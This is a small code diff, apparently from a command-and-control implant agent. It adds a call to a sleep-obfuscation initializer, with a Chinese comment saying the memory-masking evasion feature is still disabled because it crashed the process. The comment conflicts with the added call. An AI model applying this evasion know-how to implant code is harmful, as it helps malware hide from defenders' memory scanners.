@@ -207,6 +207,10 @@ DWORD WINAPI AgentMain(LPVOID lpParam)
 	if (initDelay > 0)
 		mySleep(initDelay);
 
+	/* 睡眠掩码暂不启用：掩码自己的登记表就在 .data/.bss 里，加密后会把
+	   区域表本身也加密掉 -> 醒来解密读到脏数据 -> 崩溃（实测：1 个心跳后进程退出）。
+	   要做对得把登记表放进独立段并排除，见 MSE-EVASION.md §10。 */
+	SleepObfInit();
 	g_Connector = CreateConnector();
 
 	g_AsyncBofManager = new Boffer();
